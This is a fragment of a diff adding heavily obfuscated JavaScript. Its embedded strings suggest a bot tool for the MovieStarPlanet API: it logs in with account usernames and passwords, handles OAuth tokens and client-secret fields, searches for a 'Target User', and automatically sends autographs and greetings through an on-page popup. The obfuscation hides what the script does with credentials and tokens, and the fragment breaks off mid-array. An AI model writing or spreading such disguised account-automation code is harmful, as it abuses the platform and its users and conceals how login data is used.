+      cclwz: "  font-wei",
+      kihtq: "e\n        ",
+      VdefG: "          ",
+      XKezz: "TWTBq",
+      yDMuH: "label",
+      iCHih: "57-.22-1.1",
+      ZEBVM: "ubCFZ",
+      IQXfa: "return (fu",
+      jEtuC: "fetchProfi",
+      udJWE: "referredGa",
+      yJjil: "aXMCH",
+      EtCNg: "forEach",
+      JQewt: "C17.94 4.7",
+      Mbgxh: "text-trans"
+    };
+    _0x332126.UeIna = 'Pysoe';
+    _0x332126.dTgMw = "center;\n  ";
+    _0x332126.pUWeb = "24 24\" fil";
+    _0x332126.aHpol = 'TTVCt';
+    _0x332126.SXAKs = "gzMtU";
+    _0x332126.ZYltq = "** on **";
+    _0x332126.VNfZR = "8.33-.39.7";
+    _0x332126.ihBby = "670ff;\n   ";
+    _0x332126.ZSuJd = "12241620AYfKCv";
+    _0x332126.UXlLy = 'ault';
+    _0x332126.XgKBC = "❌ Target u";
+    _0x332126.auAdu = "size: 11px";
+    _0x332126.iPuxA = "ncgcE";
+    _0x332126.FeLDf = "T format";
+    _0x332126.JYCyk = "title";
+    _0x332126.lVyUO = 'ont-weight';
+    _0x332126.ESije = ".89-2.12s.";
+    _0x332126.mjZUu = "padding: 1";
+    _0x332126.TYLQV = "nts";
+    _0x332126.YPhTI = '.mspapis.c';
+    _0x332126.MIcRI = "1;\n    ";
+    _0x332126.oFdLt = "rn this\")(";
+    _0x332126.VKQWp = "value";
+    _0x332126.BmNxn = "Id found i";
+    _0x332126.jRJUY = "button";
+    _0x332126.tEXSH = "GaXfV";
+    _0x332126.gBzce = 'split';
+    _0x332126.QNhHF = "receiverPr";
+    _0x332126.aLMYF = '/federatio';
+    _0x332126.BKdOx = "cvfIU";
+    _0x332126.ZwPXh = "   right: ";
+    _0x332126.TVRjX = "x 24px rgb";
+    _0x332126.eUDUd = 'GtCwJ';
+    _0x332126.KvfJP = ") {\n      ";
+    _0x332126.CHjHf = "nTBMr";
+    _0x332126.hqEOV = function (_0x5c18f6, _0x5c03af) {
+      return _0x5c18f6 - _0x5c03af;
+    };
+    _0x332126.groLB = function (_0x5a8a53, _0xca0347) {
+      return _0x5a8a53 - _0xca0347;
+    };
+    function _0x24949b(_0x1a5d92, _0x317f58, _0x4a9c54, _0x553a15) {
+      if (_0x332126.CHjHf === 'GRZHx') {
+        const _0x1b0725 = ["acr_values", "items", "AwiIv", "\n        b", "isplay: fl", "  cursor: ", "3c-.01 0-.", "wuMEc", "7-.03c-1.5", "50OnNlY3Jl", "CMuMw", "ckYiP", " 0.2s;\n   ", 'qFZsN', "', 'Helvet", "France", ".12-1.89 2", " margin-bo", "ttom: 12px", "cvzVY", "hite;\n    ", 'und.', ", Arial, s", "e: $pageSi", "ion", "n/json", ".95c0 .02.", "❌ No login", "idth: 360p", "acRUk", "Int, $pref", "      tran", "$region: S", "      ", "click", "Cqvlk", "Hqmwm", "zaPNl", "s: 8px;\n  ", "raphql", "random", " 5.25-2.65", "⚠️ Unexpect", "container", "nts: auto;", "      curs", '3|1|0|2|8|', "Bearer ", "wEPpr", '-.17.33-.2', "pageSize=1", "        bo", "iQYdA", "readText", "preventDef", "22.17.33.2", "⚠ Must be ", "     }\n   ", "Speph", 'tbyya', "disabled", "grabbing", "\n        f", "RgAdf", 'onRange', "  color: w", "qWbYB", "05-.02.07-", "ect a vali", "6;\n       ", "r: ", "      alig", "https://eu", "UXGWR", "#50C878", "05-.01.07.", "2.61.68 1.", "#828790ff", " Int, $cur", "xDqkh", "s: center;", "lGPGA", "a(0, 0, 0,", "th: 100%;\n", "ransition:", "Finland", "       }\n ", ".01-.05.06", "low-y: aut", "papis.com", 'slice', "https://di", "now", "United Kin", "margin-top", "und: #5865", "qqULA", "84-2.12 1.", 'token.', "h, pageSiz", "ike Gecko)", "#5865f2", " flex;\n   ", "dEiGc", "stringify", "uJLTI", "   positio", "        co", "   font-si", "    paddin", "json", 'hpSMt', "        he", "ss started", "472.124 Sa", "Please sel", "yjOny", "sBwQu", "ow: hidden", "dding: 8px", "gXhea", 'KVIhY', "     align", "XcvvP", "ter;\n     ", "jdzjK", "ursor: poi", "UhTzw", "en: ", 'Qzpcg', " 0 .07-.02", "c-.01-.01-", ".09 0 0 0-", "or: #b9bbb", "nBVDb", "rsor: poin", "Sweden", "select", "qUIJr", "1.17-.84 2", "89 2.12z\"/", "0px;\n     ", '.26-2.93.7', 'tart', "00&page=1&", "e_access", '0c.02-.01.', "</svg>\n   ", "UDCed", " 0.3);\n   ", "on the sam", "verify cre", ".03-3.1 11", "ex: 10000;", "ng login: ", 'ferredGame', "/edgerelat", "01c.11.09.", "width", "transition", '#202225', "rder-radiu", "hUluf", " top: 50%;", "/profileid", ".04-.09c-.", "bbe;\n     ", "-items: ce", "$currentPa", "r: move;\n ", "    font-s", "sorku", 'fWHlH', "cIlRD", "mavzY", "dding: 4px", "px solid #", "kDanQ", "r;\n       ", "log", "b9bbbe;\n  ", ".57 10.55 ", "setSelecti", " found wit", 'rTsGm', "POST", "tity/conne", "   user-se", "client_id", '6-.54-1.09', "mily: mono", "         r", "Backspace", " /* ADD TH", "mouseup", "zGGRS", 'SPEWR', "ol-popup", "Content-Ty", "oQrMc", "left: 0;\n ", "en;\n      ", "        di", " 1.9.96 1.", "apply", "LmidA", "bind", "Autograph ", ".01c3.44 1", "dentials.", "8-.01-.11c", 'etter-spac', "bTxSD", 'padding-bo', "szkKg", 'pleWebKit/', "Gecko) Chr", "        cu", "fAfvG", "Start", "       bor", "wepdw", " String!, ", "ttom: 6px;", "18DzbXNW", "0_15_7) Ap", "erXUU", "top", "px;\n      ", "ileSearch(", "rm-urlenco", "ula offlin", "enter;\n   ", "ound: #404", 'user_agent', "pbBMz", "200px", "19.27 5.33", "lumn;\n    ", "#4752c4", 'yCap', 'wToMn', "VHyTz", "nter;\n    ", "ne;\n      ", '/loginiden', "touchend", "st error: ", ".57 7.15 1", "lor: white", "ly: inheri", "d server f", "    transi", "8JOhZcM", "iBTts", "a16.09 16.", "ection: co", "   justify", "#b9bbbe", 'blur', ": backgrou", 'EcHVZ', "https://us", "yHsAI", "getTargetI", "wSUDx", "olor: #616", "wIGPw", "ght: 60px;", "t;\n       ", "7706D824BB", 'pageSize', "n-items: c", "dA==", "\n    ", "type", '74c.03.01.', "AAZCA", "hzkzb", "\n        p", "uto proces", ";\n        ", "NtBSC", "-1.74c.02-", "discord-to", "     color", "oCBsj", "sition: bo", " color: wh", " format", "       lin", "tRCSK", 'wjBIr', "-.04.09c.3", "color", "ccess toke", "client_sec", ") AppleWeb", "scrollTop", "IS LINE */", "tartsWith:", "8px;\n    ", "ady exists", "   box-siz", "c.4-.55.76", 'ukrAP', '5c.04.03.0', "agYsG", "nt-size: 1", "yjkuH", "UIwCN", 'hSQSy', "tNjek", 'ointer-eve', "GrRzu", "loginId", 'Fppbl', "User-Agent", "DMVPT", "2 14.91c-1", "o;\n       ", " Helvetica", "r-box;\n   ", "  height: ", "move;\n    ", "zZoVs", "202225;\n  ", 'MRCTD', "olor: whit", ": block;\n ", "p: 8px;\n  ", "cItoR", "text", "d: String!", "iFVJi", "ry GetProf", "JHIJx", 'target', 'fLhhl', 'aqijV', "Popup alre", "grant_type", "ge) {\n    ", "Login erro", "auto reque", "key", "qMvCO", 'pointerEve', 'repeat', "3|0|9|1|2", "5c;\n      ", "uLqLr", "EGvVb", "  avatar(p", "0 (Windows", 'selectionE', "argin-top:", "innerHTML", 'grGQB', "$startsWit", "e;\n       ", 'EQVKj', "ing: borde", 'Vaemk', "vipCheckbo", ": color 0.", " - ", "touchstart", ".02-.02-.0", "Error in a", "     borde", ": 600;\n   ", "fsYwo", "essToken", "lect: none", "wcPaJ", "    justif", "ken", "splay: non", "ed: ", "floor", "  flex-dir", "❌ Failed t", "content: s", "dblclick", ".2s;\n    ", "exception", "__proto__", "Enter cust", "  align-it", 'afNUu', "YPfyu", "input", "parse", "  color: #", 'ctrlKey', '#4f545c', 'wtuww', "#00aff4", 'jWHYq', "greetingTy", "o log in, ", "div", "server", 'pKUQw', "cssText", 'mYwaU', "selectionS", 'fixed', "     z-ind", "BsyLF", "\n        d", "getValue", "yEhim", "4-.02zM8.5", "ent", "     curso", "idth: 100%", "Error duri", "HkKOU", "09 0 0 0-4", "83 2.12-1.", 'BYrTv', "custom", "ed profile", "white", "3677735HdChLz", "ation", "ems: cente", "rnOVH", "United Sta", "Color\">\n  ", 'cDhhR', '360px', "d profileI", "ord", "3043164kanReT", "zDzVp", "qQTfE", "bwyMQ", "Refresh er", "  display:", "transform", "osition: f", "getBoundin", "tmIqn", 'Username', 'dvzNA', "ze, page: ", "checked", "ans-serif;", "logins/", "none", "89-2.12c1.", "KFiUy", "6-.53 1.09", "cursor", " center;\n ", "ackground:", ": rgba(0, ", " sent ✅", "tes", " gap: 6px;", "n/x-www-fo", "-.95-1.89-", "Kit/537.36", "4.09-.01.1", "        pa", "accessToke", ": 16px;\n  ", "form: uppe", "ypnBK", "wBox=\"0 0 ", "Ireland", "lJbtb", "logContain", "Close", "textarea", "kVxpp", "06 0 1.9.9", "ze: 12px;\n", "GuMuL", "Basic dW5p", "ofileId", "er-radius:", "IYiPk", "sendAuto", "    overfl", " padding: ", 'LiPIN', "1.89-.95-1", "oImIk", "  gap: 8px", 'keydown', "3-.03.03-.", 'gpzCL', "ded", ".8 0c-.14-", "is VIP", "openid neb", "tlHgN", "HaYQi", "iFpmd", "\"20\" heigh", "2c0 1.17-.", "space;\n   ", "arwdH", "tion: all ", "Tzwzy", "applicatio", " (KHTML, l", "Enter", "SpmWy", "warn", "rKBtS", "t=\"20\" vie", " Edge/91.0", "r: pointer", 'Netherland', 'padStart', "06.02.09.0", "1-4.27 1.3", "isArray", "display: f", "height: 50", " 3.45-1.33", "currentPag", "aPbwV", "Hide", "cawYJ", "Id) {\n    ", "JlLXK", "clientX", "537.36 (KH", "generateUs", "der: 1px s", "ser not fo", "BnnLK", "   }\n     ", ".04-.03-.0", ".864.59", "auto", "status", "nd: #2f313", "toLocaleTi", "touches", "trace", "Mozilla/5.", "         m", "     nodes", "les found.", "mouseleave", "argin: 0;\n", "nodes", "username", "RkcmQ", "ginsWith: ", "\n        m", "table", "RrSSh", "KfcGC", "5|7|4|8|6|", "LwQLI", "       que", 'HdoaD', "Your passw", "ttom: 16px", "25;\n      ", "RKzmU", "-secure.ms", "align-item", "order: non", "JjmGk", "createElem", " 0, 0.5)", "o decode a", 'yynMI', "No players", "rname", 'backdropFi', "position", "Auto proce", '.11-.08.22', "         o", "5417613oMWrAS", " ID: ", "Authorizat", "decodeToke", "HTTP ", "ition: abs", "writeText", 'dfOZB', 'qjfbi', 'ById', "   margin-", "g: 8px;\n  ", "XmROa", "move", "ght: 600;\n", "vvahF", 'JyhcQ', "Target Use", " width: 20", 'DTeWx', "\n        c", "wZRKs", "mnvRG", "100%;\n    ", 'fUPMt', "lex;\n     ", 'cjAKp', ".02-.04-.0", "Germany", "gameId:j68", " font-size", "     heigh", "vKPoP", "37.36", "Profile fe", 'bSSEh', '64.78c-.04', 'fari/537.3', "      bord", 'secret', "ight: 100%", "jgsSz", "left", "gMBBc", "❌ No profi", ".07.03c-.1", "tom: 1px s", "ionships/g", "02c-2.72 4", "ica Neue',", "pJeXH", "UfMCk", "ing: 0.5px", "o fetch pr", "lter", "Login fail", 'SendGreeti', "ont-family", '50px', "#da373c", "nmRIP", "EdAQL", "Xewcu", 'Server', "nWTmT", "     font-", "ing target", "background", "access_tok", "-radius: 3", "eRadA", 'mZaYO', " border: 1", 'aqMlU', 'order-radi', "Norway", "Poland", "   width: ", " Chrome/91", "2px;\n     ", " all 0.3s ", "vBtJX", "ex;\n      ", 'appendChil', "Failed to ", 'length', "olid #2022", 'zLFvy', "VZwPz", "     margi", 'height', "zpgJo", "       tra", "ngateway/g", "clientY", "gXFVX", "-.78c-.04-", "st failed:", "   display", 'raphql/gra', "dow: 0 16p", "98986zeBcvH", "    top: 0", " 3.53 2.12", "stopPropag", "jojOJ", "toString", "refreshAcc", "none;\n    ", "sh; Intel ", " id\n      ", "_blank", 'error', "TkKmj", "r: none;\n ", ".12 1.89-2", "        ga", "profiles", "refresh_to", "    ", "Error gett", "-content: ", "2s;\n      ", "    backgr", ";\n    ", "nsform: tr", "   font-we", "         b", 'borderColo', "utline: no", " 8px;\n    ", "textConten", "ize: 14px;", "nction() ", "margin", "bottom: 4p", 'YcOEJ', " NT 10.0; ", "l=\"current", "  backgrou", "removeChil", "body", "jrMiB", "        fo", "Turkey", "rwBYv", "ctor(\"retu", "Invalid JW", ".12c1.06 0", "5c1.8 1.32", "     width", 'llYUh', 'les', "gdom", "om server ", "ldAuz", "ret", "scope", "Denmark", "rcase;\n   ", 'variables', "5c.02-.02.", "Your usern", "clipboard", "URL", ".07-3.47 8", "checkbox", ".0.4472.12", "getElement", "    border", " 3px;\n    ", "50%);\n    ", 'QyTIU', "ror: ", "0;\n       ", "CHBJI", "6 1.89 2.1", "583410vYaNGT", "1.07.56-1.", "ZgJtQ", "display", "ofiles.", "selected", 'jJxkk', 'stener', 'jJAkV', "ADuaE", 'ofiles(reg', "     ", "  font-wei", "h username", 'Show', "XdtAl", "erredGameI", "Autograph", 'socQQ', "5|9|4|7|6", 'style', "6px;\n     ", "e\n        ", "          ", "TWTBq", "<path d=\"M", "label", "57-.22-1.1", "Running...", "jDphY", "ubCFZ", "return (fu", "scrollHeig", "fetchProfi", "LaumP", "ss stopped", "referredGa", "aXMCH", "data", 'NegqI', "forEach", "n-bottom: ", 'RSbsv', "C17.94 4.7", "text-trans", 'botLogin', "change", "placeholde", "RIJrV", "svg width=", ": none;\n  ", _0x332126.UeIna, "\n        w", "meString", "e-height: ", "ixed;\n    ", _0x332126.dTgMw, _0x332126.pUWeb, "dgCOe", _0x332126.aHpol, _0x332126.SXAKs, "Password", "addEventLi", _0x332126.ZYltq, 'totalCount', "htmlFor", _0x332126.VNfZR, _0x332126.ihBby, 'anslateY(-', _0x332126.ZSuJd, "or: pointe", _0x332126.UXlLy, _0x332126.XgKBC, _0x332126.auAdu, "  justify-", "password", "$pageSize:", _0x332126.iPuxA, _0x332126.FeLDf, "SCYxe", 'Minimize', _0x332126.JYCyk, "scord.gg/D", "ion: $regi", "mouseenter", _0x332126.lVyUO, "ZNZWk", "f2;\n      ", "console", " none;\n   ", "query", _0x332126.ESije, _0x332126.mjZUu, "rom the dr", _0x332126.TYLQV, 'rder-color', "ome/91.0.4", _0x332126.YPhTI, "mFCwp", _0x332126.MIcRI, _0x332126.oFdLt, "\n         ", "yCSjn", " #36393f;\n", "x;\n       ", "kDXtd", _0x332126.VKQWp, "GTGOz", _0x332126.BmNxn, 'TZOnT', 'erAgent', 'PCUXc', _0x332126.jRJUY, "focus", "24mIVkXz", _0x332126.tEXSH, "option", "02.01-.03.", "370559tUMOtz", "AtBtx", _0x332126.gBzce, _0x332126.QNhHF, "rgba(0, 0,", _0x332126.aLMYF, "Auto Tool", "startsWith", "ing: 16px;", _0x332126.BKdOx, "headers", "ease;\n    ", "fzsbv", _0x332126.ZwPXh, "Win64; x64", _0x332126.TVRjX, "44b;\n     ", _0x332126.eUDUd, _0x332126.KvfJP, " Next: "];
+        _0x3e5494 = function () {
+          return _0x1b0725;
+        };
+        return _0x39ce95();
+      } else {
+        return _0x485057(_0x332126.hqEOV(_0x1a5d92, -1818) - 910, _0x317f58);
+      }
+    }
+    try {
+      const _0x2f4d33 = new _0x226baf();
+      await _0x2f4d33.botLogin(_0x1d72e2.server, _0x1d72e2.username, _0x1d72e2[_0x24949b(19, 438, 337, -431)], _0x1d72e2[_0x24949b(-480, -498, -374, -675)]);
+      _0x455280++;
+      const _0x28d7f9 = _0x455280[_0x24949b(-127, -244, 105, -258)]().padStart(2, '0');
+      _0x4965b3("Autograph " + _0x28d7f9 + _0x24949b(-357, -472, -606, -451));
+      _0x2987f6();
+    } catch (_0x437aff) {
+      if (_0x24949b(-418, -412, -356, -174) === _0x24949b(-418, -534, -298, -258)) {
+        console[_0x24949b(-121, -474, -396, -1)]("Error in auto process:", _0x437aff);
+      } else {
+        const _0xba4fa7 = _0x2e812a.createElement(_0x24949b(60, 357, -24, 47));
+        _0xba4fa7.value = _0x27be9f.value;
+        _0xba4fa7.textContent = _0xdee629[_0x24949b(-485, -409, -310, -108)];
+        if (_0x1861ee[_0x24949b(142, 325, -252, -277)]) {
+          _0xba4fa7.disabled = true;
+          _0xba4fa7.selected = true;
+        }
+        _0x1e44bc.appendChild(_0xba4fa7);
+      }
+    }
+  }
+  function _0xc6f4be(_0x1a02e8 = false) {
+    const _0x3489bc = {
+      "NegqI": "Please select a vali" + _0x2ede66(638, 208, 300, 273) + _0x2ede66(964, 912, 626, 876) + 'opdown.'
+    };
+    if (_0x2ede66(-238, -245, -640, 206) === _0x2ede66(35, 671, -303, 206)) {
+      if (_0x4fcefa && _0x2b6ce8) {
+        if (_0x2ede66(787, 883, 449, 559) === _0x355432[_0x2ede66(350, 343, 432, 934)]) {
+          _0x16bf65(_0x3489bc[_0x2ede66(493, 486, 434, 822)]);
+          return;
+        } else {
+          const _0x4a01f7 = new Date();
+          const _0xa81c6f = _0x2b6ce8 - _0x4a01f7;
+          const _0x4963eb = Math[_0x2ede66(352, 426, 14, 402)](_0x355432[_0x2ede66(338, 331, 394, 987)](_0xa81c6f, 3600000));
+          const _0x3d3e52 = Math[_0x2ede66(329, 515, -9, 402)](_0xa81c6f % 3600000 / 60000);
+          const _0x4a6e13 = Math[_0x2ede66(-376, -383, 92, 402)](_0xa81c6f % 60000 / 1000);
+          let _0x370598;
+          if (_0x1a02e8) {
+            if (_0x2ede66(892, 885, 130, 1026) === _0x2ede66(317, 310, 186, 1026)) {
+              _0x370598 = _0x3d3e52 + "m " + _0x4a6e13 + 's';
+            } else {
+              _0x1f7ab0.log("❌ Target user not found.");
+              return;
+            }
+          } else {
+            if ("nWTmT" === _0x2ede66(-174, -181, -428, 670)) {
+              _0x370598 = _0x4963eb > 0 ? _0x4963eb + "h " + _0x3d3e52 + "m " + _0x4a6e13 + 's' : _0x3d3e52 + "m " + _0x4a6e13 + 's';
+            } else {
+              const _0x1cc367 = _0x106025 ? function () {
+                if (_0x2c2df2) {
+                  const _0x1d83b5 = _0x23ff9e[_0x2ede66(-880, -812, -1218, 226)](_0x5a9476, arguments);
+                  _0x29d911 = null;
+                  return _0x1d83b5;
+                }
+              } : function () {};
+              _0x41bde7 = false;
+              return _0x1cc367;
+            }
+          }
+          _0x2f3532.textContent = _0x2ede66(754, 439, 416, 811) + _0x2ede66(527, 520, 154, 920) + _0x370598;
+          setTimeout(() => _0xc6f4be(_0x1a02e8), 1000);
+        }
+      }
+    } else {
+      _0x355432[_0x2ede66(-207, -214, -124, 517)](_0x464357, _0x2ede66(609, 602, 300, 661) + _0x2ede66(39, 32, -707, 401) + _0x27989d.status);
+      return null;
+    }
+  }
+  _0x2487de[_0x2ede66(772, 1169, 928, 845) + "stener"](_0x2ede66(1125, 1123, 940, 955), function (_0x18195c) {
+    _0x18195c.stopPropagation();
+    _0x45bd17();
+  });
+  _0x3ef0ad[_0x2ede66(701, 1230, 1133, 845) + "stener"]("click", function () {
+    document.body.removeChild(_0x3f5049);
+  });
+  _0x9870e2[_0x2ede66(858, 748, 524, 845) + 'stener']("dblclick", function (_0x408325) {
+    _0x408325.stopPropagation();
+    _0x45bd17();
+  });
+  _0x2902f9.appendChild(_0x9870e2);
+  _0x2902f9.appendChild(_0xa3eb9c);
+  _0x3f5049.appendChild(_0x2902f9);
+  document.body[_0x2ede66(1075, 751, 372, 689) + 'd'](_0x3f5049);
+  setTimeout(function () {
+    _0x4c80e6.select.focus();
+  }, 100);
+})();
+function _0x485057(_0x36b560, _0x2ea3e3) {
+  const _0x152bfe = _0x19f620();
+  _0x485057 = function (_0x199c67, _0x4f21de) {
+    _0x199c67 = _0x199c67 - 234;
+    let _0x6871cb = _0x152bfe[_0x199c67];
+    return _0x6871cb;
+  };
+  return _0x485057(_0x36b560, _0x2ea3e3);
+}
+function _0x19f620() {
+  const _0x2b7128 = ["acr_values", "items", "AwiIv", "\n        b", "isplay: fl", "  cursor: ", "3c-.01 0-.", "wuMEc", "7-.03c-1.5", "50OnNlY3Jl", "CMuMw", "ckYiP", " 0.2s;\n   ", "qFZsN", "', 'Helvet", 'France', ".12-1.89 2", " margin-bo", "ttom: 12px", "cvzVY", "hite;\n    ", "und.", ", Arial, s", "e: $pageSi", 'ion', 'n/json', ".95c0 .02.", "❌ No login", "idth: 360p", "acRUk", "Int, $pref", "      tran", "$region: S", "      ", 'click', "Cqvlk", "Hqmwm", 'zaPNl', "s: 8px;\n  ", 'raphql', "random", " 5.25-2.65", "⚠️ Unexpect", 'container', "nts: auto;", "      curs", "3|1|0|2|8|", "Bearer ", "wEPpr", "-.17.33-.2", "pageSize=1", "        bo", 'iQYdA', "readText", "preventDef", "22.17.33.2", "⚠ Must be ", "     }\n   ", 'Speph', "tbyya", "disabled", "grabbing", "\n        f", 'RgAdf', "onRange", "  color: w", "qWbYB", "05-.02.07-", "ect a vali", "6;\n       ", "r: ", "      alig", 'https://eu', "UXGWR", '#50C878', "05-.01.07.", "2.61.68 1.", "#828790ff", " Int, $cur", "xDqkh", "s: center;", 'lGPGA', "a(0, 0, 0,", "th: 100%;\n", "ransition:", 'Finland', "       }\n ", '.01-.05.06', "low-y: aut", 'papis.com', "slice", "https://di", "now", "United Kin", "margin-top", "und: #5865", 'qqULA', "84-2.12 1.", 'token.', "h, pageSiz", "ike Gecko)", "#5865f2", " flex;\n   ", "dEiGc", "stringify", "uJLTI", "   positio", "        co", "   font-si", "    paddin", "json", "hpSMt", "        he", "ss started", "472.124 Sa", "Please sel", "yjOny", "sBwQu", "ow: hidden", "dding: 8px", "gXhea", 'KVIhY', "     align", "XcvvP", "ter;\n     ", "jdzjK", "ursor: poi", "UhTzw", "en: ", 'Qzpcg', " 0 .07-.02", "c-.01-.01-", ".09 0 0 0-", "or: #b9bbb", "nBVDb", "rsor: poin", "Sweden", "select", "qUIJr", "1.17-.84 2", "89 2.12z\"/", "0px;\n     ", ".26-2.93.7", "tart", "00&page=1&", "e_access", "0c.02-.01.", "</svg>\n   ", 'UDCed', " 0.3);\n   ", "on the sam", "verify cre", ".03-3.1 11", "ex: 10000;", "ng login: ", "ferredGame", "/edgerelat", "01c.11.09.", "width", "transition", "#202225", "rder-radiu", "hUluf", " top: 50%;", "/profileid", ".04-.09c-.", "bbe;\n     ", "-items: ce", "$currentPa", "r: move;\n ", "    font-s", "sorku", "fWHlH", "cIlRD", "mavzY", "dding: 4px", "px solid #", 'kDanQ', "r;\n       ", "log", "b9bbbe;\n  ", ".57 10.55 ", "setSelecti", " found wit", 'rTsGm', "POST", 'tity/conne', "   user-se", 'client_id', "6-.54-1.09", "mily: mono", "         r", "Backspace", " /* ADD TH", 'mouseup', 'zGGRS', "SPEWR", 'ol-popup', "Content-Ty", "oQrMc", "left: 0;\n ", "en;\n      ", "        di", " 1.9.96 1.", "apply", 'LmidA', "bind", "Autograph ", ".01c3.44 1", "dentials.", "8-.01-.11c", 'etter-spac', "bTxSD", 'padding-bo', 'szkKg', 'pleWebKit/', "Gecko) Chr", "        cu", 'fAfvG', "Start", "       bor", "wepdw", " String!, ", "ttom: 6px;", '18DzbXNW', "0_15_7) Ap", "erXUU", "top", "px;\n      ", 'ileSearch(', "rm-urlenco", "ula offlin", "enter;\n   ", "ound: #404", "user_agent", "pbBMz", "200px", "19.27 5.33", "lumn;\n    ", '#4752c4', "yCap", "wToMn", 'VHyTz', "nter;\n    ", "ne;\n      ", '/loginiden', 'touchend', "st error: ", ".57 7.15 1", "lor: white", "ly: inheri", "d server f", "    transi", "8JOhZcM", "iBTts", "a16.09 16.", "ection: co", "   justify", "#b9bbbe", 'blur', ": backgrou", "EcHVZ", "https://us", "yHsAI", "getTargetI", 'wSUDx', "olor: #616", "wIGPw", "ght: 60px;", "t;\n       ", '7706D824BB', "pageSize", "n-items: c", "dA==", "\n    ", 'type', "74c.03.01.", "AAZCA", "hzkzb", "\n        p", "uto proces", ";\n        ", "NtBSC", "-1.74c.02-", "discord-to", "     color", "oCBsj", "sition: bo", " color: wh", " format", "       lin", "tRCSK", "wjBIr", "-.04.09c.3", 'color', "ccess toke", 'client_sec', ") AppleWeb", "scrollTop", "IS LINE */", 'tartsWith:', "8px;\n    ", "ady exists", "   box-siz", "c.4-.55.76", "ukrAP", "5c.04.03.0", "agYsG", "nt-size: 1", "yjkuH", "UIwCN", "hSQSy", "tNjek", 'ointer-eve', "GrRzu", 'loginId', 'Fppbl', 'User-Agent', "DMVPT", "2 14.91c-1", "o;\n       ", " Helvetica", "r-box;\n   ", "  height: ", "move;\n    ", "zZoVs", "202225;\n  ", "MRCTD", "olor: whit", ": block;\n ", "p: 8px;\n  ", "cItoR", "text", "d: String!", "iFVJi", "ry GetProf", "JHIJx", "target", "fLhhl", "aqijV", "Popup alre", "grant_type", "ge) {\n    ", "Login erro", "auto reque", "key", "qMvCO", 'pointerEve', "repeat", "3|0|9|1|2", "5c;\n      ", 'uLqLr', "EGvVb", "  avatar(p", "0 (Windows", "selectionE", "argin-top:", "innerHTML", "grGQB", '$startsWit', "e;\n       ", "EQVKj", "ing: borde", "Vaemk", 'vipCheckbo', ": color 0.", " - ", 'touchstart', ".02-.02-.0", "Error in a", "     borde", ": 600;\n   ", "fsYwo", "essToken", "lect: none", "wcPaJ", "    justif", 'ken', "splay: non", "ed: ", "floor", "  flex-dir", "❌ Failed t", "content: s", "dblclick", ".2s;\n    ", "exception", "__proto__", "Enter cust", "  align-it", "afNUu", "YPfyu", 'input', 'parse', "  color: #", "ctrlKey", "#4f545c", "wtuww", '#00aff4', "jWHYq", "greetingTy", "o log in, ", "div", "server", "pKUQw", "cssText", 'mYwaU', 'selectionS', "fixed", "     z-ind", 'BsyLF', "\n        d", "getValue", "yEhim", "4-.02zM8.5", "ent", "     curso", "idth: 100%", "Error duri", "HkKOU", "09 0 0 0-4", "83 2.12-1.", 'BYrTv', "custom", "ed profile", "white", "3677735HdChLz", "ation", "ems: cente", "rnOVH", "United Sta", "Color\">\n  ", "cDhhR", "360px", "d profileI", "ord", "3043164kanReT", "zDzVp", "qQTfE", "bwyMQ", "Refresh er", "  display:", 'transform', "osition: f", "getBoundin", "tmIqn", 'Username', "dvzNA", "ze, page: ", "checked", "ans-serif;", "logins/", "none", '89-2.12c1.', "KFiUy", "6-.53 1.09", "cursor", " center;\n ", "ackground:", ": rgba(0, ", " sent ✅", "tes", " gap: 6px;", "n/x-www-fo", "-.95-1.89-", "Kit/537.36", '4.09-.01.1', "        pa", "accessToke", ": 16px;\n  ", "form: uppe", "ypnBK", "wBox=\"0 0 ", "Ireland", "lJbtb", "logContain", "Close", "textarea", "kVxpp", "06 0 1.9.9", "ze: 12px;\n", "GuMuL", "Basic dW5p", 'ofileId', "er-radius:", 'IYiPk', "sendAuto", "    overfl", " padding: ", "LiPIN", '1.89-.95-1', "oImIk", "  gap: 8px", "keydown", '3-.03.03-.', "gpzCL", "ded", ".8 0c-.14-", "is VIP", "openid neb", 'tlHgN', 'HaYQi', "iFpmd", "\"20\" heigh", "2c0 1.17-.", "space;\n   ", "arwdH", "tion: all ", "Tzwzy", "applicatio", " (KHTML, l", "Enter", "SpmWy", "warn", 'rKBtS', "t=\"20\" vie", " Edge/91.0", "r: pointer", 'Netherland', 'padStart', "06.02.09.0", "1-4.27 1.3", "isArray", "display: f", "height: 50", " 3.45-1.33", "currentPag", "aPbwV", "Hide", "cawYJ", "Id) {\n    ", 'JlLXK', "clientX", "537.36 (KH", 'generateUs', "der: 1px s", "ser not fo", "BnnLK", "   }\n     ", ".04-.03-.0", '.864.59', "auto", "status", "nd: #2f313", "toLocaleTi", "touches", "trace", "Mozilla/5.", "         m", "     nodes", "les found.", "mouseleave", "argin: 0;\n", "nodes", 'username', 'RkcmQ', "ginsWith: ", "\n        m", "table", 'RrSSh', 'KfcGC', "5|7|4|8|6|", "LwQLI", "       que", "HdoaD", "Your passw", "ttom: 16px", "25;\n      ", "RKzmU", '-secure.ms', "align-item", "order: non", "JjmGk", "createElem", " 0, 0.5)", "o decode a", "yynMI", "No players", "rname", 'backdropFi', 'position', "Auto proce", ".11-.08.22", "         o", "5417613oMWrAS", " ID: ", 'Authorizat', "decodeToke", "HTTP ", "ition: abs", "writeText", 'dfOZB', "qjfbi", "ById", "   margin-", "g: 8px;\n  ", 'XmROa', "move", "ght: 600;\n", 'vvahF', 'JyhcQ', "Target Use", " width: 20", "DTeWx", "\n        c", "wZRKs", "mnvRG", "100%;\n    ", "fUPMt", "lex;\n     ", "cjAKp", ".02-.04-.0", 'Germany', "gameId:j68", " font-size", "     heigh", 'vKPoP', '37.36', "Profile fe", "bSSEh", "64.78c-.04", "fari/537.3", "      bord", 'secret', "ight: 100%", "jgsSz", "left", 'gMBBc', "❌ No profi", ".07.03c-.1", "tom: 1px s", "ionships/g", "02c-2.72 4", "ica Neue',", "pJeXH", "UfMCk", "ing: 0.5px", "o fetch pr", "lter", "Login fail", "SendGreeti", 'ont-family', "50px", "#da373c", "nmRIP", "EdAQL", "Xewcu", "Server", "nWTmT", "     font-", "ing target", "background", "access_tok", "-radius: 3", "eRadA", "mZaYO", " border: 1", "aqMlU", "order-radi", "Norway", "Poland", "   width: ", " Chrome/91", "2px;\n     ", " all 0.3s ", "vBtJX", "ex;\n      ", "appendChil", "Failed to ", "length", "olid #2022", "zLFvy", "VZwPz", "     margi", 'height', "zpgJo", "       tra", "ngateway/g", "clientY", "gXFVX", "-.78c-.04-", "st failed:", "   display", "raphql/gra", "dow: 0 16p", "98986zeBcvH", "    top: 0", " 3.53 2.12", 